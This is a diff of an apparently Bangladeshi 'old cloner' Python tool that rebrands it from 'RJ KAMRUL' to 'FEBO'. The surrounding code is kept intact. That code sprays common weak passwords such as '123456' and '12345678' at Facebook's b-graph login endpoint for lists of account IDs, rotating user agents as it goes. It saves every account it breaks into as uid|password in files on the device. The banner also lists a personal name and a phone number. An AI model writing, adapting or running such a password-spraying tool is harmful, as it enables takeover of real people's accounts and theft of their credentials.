@@ -462,11 +462,11 @@ try:
             'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36']
         return random.choice(user232_agents)
 
-    sys.stdout.write('\x1b]2;𓆩【RJ KAMRUL】𓆪 \x07')
+    sys.stdout.write('\x1b]2;𓆩【FEBO】𓆪 \x07')
                 
     def type_name_animation():
-        '''RJ KAMRUL'''
-        name = 'RJ KAMRUL'
+        '''FEBO'''
+        name = 'FEBO'
         print()
         sys.stdout.write(CYAN + BOLD + '              ')
         sys.stdout.flush()
@@ -485,25 +485,24 @@ try:
         else:
             os.system('clear')
         print()
-        print(PURPLE + '╔' + '══════════════════════════════════════════════════════════════════' + '╗' + RESET)
-        print(PURPLE + '║' + RED + '  ██╗  ██╗ █████╗ ███╗   ███╗██████╗ ██╗   ██╗██╗     ' + PURPLE + '║' + RESET)
-        print(PURPLE + '║' + ORANGE + '  ██║ ██╔╝██╔══██╗████╗ ████║██╔══██╗██║   ██║██║     ' + PURPLE + '║' + RESET)
-        print(PURPLE + '║' + YELLOW + '  █████╔╝ ███████║██╔████╔██║██████╔╝██║   ██║██║     ' + PURPLE + '║' + RESET)
-        print(PURPLE + '║' + GREEN + '  ██╔═██╗ ██╔══██║██║╚██╔╝██║██╔══██╗██║   ██║██║     ' + PURPLE + '║' + RESET)
-        print(PURPLE + '║' + CYAN + '  ██║  ██╗██║  ██║██║ ╚═╝ ██║██║  ██║╚██████╔╝███████╗' + PURPLE + '║' + RESET)
-        print(PURPLE + '║' + BLUE + '  ╚═╝  ╚═╝╚═╝  ╚═╝╚═╝     ╚═╝╚═╝  ╚═╝ ╚═════╝ ╚══════╝' + PURPLE + '║' + RESET)
-        print(PURPLE + '╠' + '══════════════════════════════════════════════════════════════════' + '╣' + RESET)
-        print(PURPLE + '║' + PINK + '             OLD CLONER RJ KAMRUL TOOL           ' + PURPLE + '║' + RESET)
-        print(PURPLE + '╠' + '══════════════════════════════════════════════════════════════════' + '╣' + RESET)
-        print(PURPLE + '║' + GREEN + '                 [ ✓ YOUR INTERNET WORKING  ✓ ]                  ' + PURPLE + '║' + RESET)
-        print(PURPLE + '╚' + '══════════════════════════════════════════════════════════════════' + '╝' + RESET)
+         
+        print(CYAN + '███████╗███████╗██████╗  ██████╗' + RESET)
+        print(CYAN + '██╔════╝██╔════╝██╔══██╗██╔═══██╗' + RESET)
+        print(CYAN + '█████╗  █████╗  ██████╔╝██║   ██║' + RESET)
+        print(CYAN + '██╔══╝  ██╔══╝  ██╔══██╗██║   ██║' + RESET)
+        print(CYAN + '██║     ███████╗██████╔╝╚██████╔╝' + RESET)
+        print(CYAN + '╚═╝     ╚══════╝╚═════╝  ╚═════╝' + RESET)
+        print(CYAN + '╔═══════════════════════════════════╗' + RESET)
+        print(CYAN + '║      ✦  TOOL INFO PANEL  ✦        ║' + RESET)
+        print(CYAN + '╚═══════════════════════════════════╝' + RESET)
+        print(GREEN + '➤ Creator        : AFNAN KHAN' + RESET)
         type_name_animation()
-        print(CYAN + '╭' + '────────────────────────────────────────────────────────────────' + '╮' + RESET)
-        print(CYAN + '│ ' + YELLOW + 'OWNER    ' + WHITE + '▶ ' + PINK + 'RJ KAMRUL ✪' + '                                     ' + CYAN + '│' + RESET)
-        print(CYAN + '│ ' + ORANGE + 'TOOLTYPE ' + WHITE + '▶ ' + GREEN + 'PAID OLD CLONER' + '                                ' + CYAN + '│' + RESET)
-        print(CYAN + '│ ' + BLUE + 'FACEBOOK ' + WHITE + '▶ ' + YELLOW + 'KAMRUL HASAN MAHI ✉' + '                         ' + CYAN + '│' + RESET)
-        print(CYAN + '│ ' + RED + 'ADMIN    ' + WHITE + '▶ ' + CYAN + '01319644658 ✆' + '                               ' + CYAN + '│' + RESET)
-        print(CYAN + '╰' + '────────────────────────────────────────────────────────────────' + '╯' + RESET)
+        print(GREEN + '➤ Operated By: anythingpaid (Premium Access)' + RESET)
+        print(GREEN + '➤ Tool Access    : Pro' + RESET)
+        print(GREEN + '➤ Current Version: 0.9' + RESET)
+        print(CYAN + '─────────────────────────────────────────────' + RESET)
+         
+         
         print()
         print(GRAY + '              ★ THANX FOR USING THIS TOOL ★' + RESET)
         print()
@@ -789,7 +788,7 @@ try:
         session = requests.session()
                     
         try:
-            sys.stdout.write(f'''\r\r\x1b[1;37m\x1b[38;5;196m+\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mKAMRUL-M1\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{loop}\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mOK\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{len(oks)}\x1b[38;5;196m)''')
+            sys.stdout.write(f'''\r\r\x1b[1;37m\x1b[38;5;196m+\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mFEBO-M1\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{loop}\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mOK\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{len(oks)}\x1b[38;5;196m)''')
             sys.stdout.flush()
             for pw in ('123456', '1234567', '12345678', '123456789'):
                 data = {
@@ -832,16 +831,16 @@ try:
                     'User-Agent': window41() }
                 res = session.post('https://b-graph.facebook.com/auth/login', data = data, headers = headers, allow_redirects = False).json()
                 if 'session_key' in res:
-                    print(f'''\r\r\x1b[1;37m>\x1b[38;5;196m├Ч\x1b[1;37m<\x1b[38;5;196m(\x1b[1;37mKAMRUL\x1b[38;5;196m) \x1b[1;97m= \x1b[38;5;46m{uid} \x1b[1;97m= \x1b[38;5;46m{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}''')
-                    open('/sdcard/KAMRUL-OLD-M1-OK.txt', 'a').write(f'''{uid}|{pw}\n''')
+                    print(f'''\r\r\x1b[1;37m>\x1b[38;5;196m├Ч\x1b[1;37m<\x1b[38;5;196m(\x1b[1;37mFEBO\x1b[38;5;196m) \x1b[1;97m= \x1b[38;5;46m{uid} \x1b[1;97m= \x1b[38;5;46m{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}''')
+                    open('/sdcard/FEBO-OLD-M1-OK.txt', 'a').write(f'''{uid}|{pw}\n''')
                     oks.append(uid)
                     ('123456', '1234567', '12345678', '123456789')
                 elif not 'www.facebook.com' in res.get('error', { }).get('message', ''):
                     continue
                             
                 try:
-                    print(f'''\r\r\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mKAMRUL\x1b[38;5;196m) \x1b[1;97m= \x1b[38;5;46m{uid} \x1b[1;97m= \x1b[38;5;46m{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}''')
-                    open('/sdcard/KAMRUL-OLD-M1-OK.txt', 'a').write(f'''{uid}|{pw}\n''')
+                    print(f'''\r\r\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mFEBO\x1b[38;5;196m) \x1b[1;97m= \x1b[38;5;46m{uid} \x1b[1;97m= \x1b[38;5;46m{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}''')
+                    open('/sdcard/FEBO-OLD-M1-OK.txt', 'a').write(f'''{uid}|{pw}\n''')
                     oks.append(uid)
                     ('123456', '1234567', '12345678', '123456789')
                 except Exception:
@@ -861,7 +860,7 @@ try:
         session = requests.session()
                     
         try:
-            sys.stdout.write(f'''\r\r\x1b[1;37m\x1b[38;5;196m+\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mKAMRUL-M2\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{loop}\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mOK\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{len(oks)}\x1b[38;5;196m)''')
+            sys.stdout.write(f'''\r\r\x1b[1;37m\x1b[38;5;196m+\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mFEBO-M2\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{loop}\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mOK\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{len(oks)}\x1b[38;5;196m)''')
             sys.stdout.flush()
             for pw in ('123456', '123123', '1234567', '12345678', '123456789'):
                 data = {
@@ -904,16 +903,16 @@ try:
                     'User-Agent': w761() }
                 res = session.post('https://b-graph.facebook.com/auth/login', data = data, headers = headers, allow_redirects = False).json()
                 if 'session_key' in res:
-                    print(f'''\r\r\x1b[1;37m>\x1b[38;5;196m├Ч\x1b[1;37m<\x1b[38;5;196m(\x1b[1;37mKAMRUL\x1b[38;5;196m) \x1b[1;97m= \x1b[38;5;46m{uid} \x1b[1;97m= \x1b[38;5;46m{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}''')
-                    open('/sdcard/KAMRUL-OLD-M2-OK.txt', 'a').write(f'''{uid}|{pw}\n''')
+                    print(f'''\r\r\x1b[1;37m>\x1b[38;5;196m├Ч\x1b[1;37m<\x1b[38;5;196m(\x1b[1;37mFEBO\x1b[38;5;196m) \x1b[1;97m= \x1b[38;5;46m{uid} \x1b[1;97m= \x1b[38;5;46m{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}''')
+                    open('/sdcard/FEBO-OLD-M2-OK.txt', 'a').write(f'''{uid}|{pw}\n''')
                     oks.append(uid)
                     ('123456', '123123', '1234567', '12345678', '123456789')
                 elif not 'www.facebook.com' in res.get('error', { }).get('message', ''):
                     continue
                             
                 try:
-                    print(f'''\r\r\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mKAMRUL\x1b[38;5;196m) \x1b[1;97m= \x1b[38;5;46m{uid} \x1b[1;97m= \x1b[38;5;46m{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}''')
-                    open('/sdcard/KAMRUL-OLD-M2-OK.txt', 'a').write(f'''{uid}|{pw}\n''')
+                    print(f'''\r\r\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mFEBO\x1b[38;5;196m) \x1b[1;97m= \x1b[38;5;46m{uid} \x1b[1;97m= \x1b[38;5;46m{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}''')
+                    open('/sdcard/FEBO-OLD-M2-OK.txt', 'a').write(f'''{uid}|{pw}\n''')
                     oks.append(uid)
                     ('123456', '123123', '1234567', '12345678', '123456789')
                 except Exception:
@@ -933,7 +932,7 @@ try:
         session = requests.session()
                     
         try:
-            sys.stdout.write(f'''\r\r\x1b[1;37m\x1b[38;5;196m+\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mKAMRUL-M3\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{loop}\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mOK\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{len(oks)}\x1b[38;5;196m)''')
+            sys.stdout.write(f'''\r\r\x1b[1;37m\x1b[38;5;196m+\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mFEBO-M3\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{loop}\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mOK\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{len(oks)}\x1b[38;5;196m)''')
             sys.stdout.flush()
             for pw in ('123456', '123123', '1234567', '12345678', '123456789'):
                 data = {
@@ -976,16 +975,16 @@ try:
                     'User-Agent': win761() }
                 res = session.post('https://b-graph.facebook.com/auth/login', data = data, headers = headers, allow_redirects = False).json()
                 if 'session_key' in res:
-                    print(f'''\r\r\x1b[1;37m>\x1b[38;5;196m├Ч\x1b[1;37m<\x1b[38;5;196m(\x1b[1;37mKAMRUL\x1b[38;5;196m) \x1b[1;97m= \x1b[38;5;46m{uid} \x1b[1;97m= \x1b[38;5;46m{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}''')
-                    open('/sdcard/KAMRUL-OLD-M3-OK.txt', 'a').write(f'''{uid}|{pw}\n''')
+                    print(f'''\r\r\x1b[1;37m>\x1b[38;5;196m├Ч\x1b[1;37m<\x1b[38;5;196m(\x1b[1;37mFEBO\x1b[38;5;196m) \x1b[1;97m= \x1b[38;5;46m{uid} \x1b[1;97m= \x1b[38;5;46m{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}''')
+                    open('/sdcard/FEBO-OLD-M3-OK.txt', 'a').write(f'''{uid}|{pw}\n''')
                     oks.append(uid)
                     ('123456', '123123', '1234567', '12345678', '123456789')
                 elif not 'www.facebook.com' in res.get('error', { }).get('message', ''):
                     continue
                             
                 try:
-                    print(f'''\r\r\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mKAMRUL\x1b[38;5;196m) \x1b[1;97m= \x1b[38;5;46m{uid} \x1b[1;97m= \x1b[38;5;46m{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}''')
-                    open('/sdcard/KAMRUL-OLD-M3-OK.txt', 'a').write(f'''{uid}|{pw}\n''')
+                    print(f'''\r\r\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mFEBO\x1b[38;5;196m) \x1b[1;97m= \x1b[38;5;46m{uid} \x1b[1;97m= \x1b[38;5;46m{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}''')
+                    open('/sdcard/FEBO-OLD-M3-OK.txt', 'a').write(f'''{uid}|{pw}\n''')
                     oks.append(uid)
                     ('123456', '123123', '1234567', '12345678', '123456789')
                 except Exception:
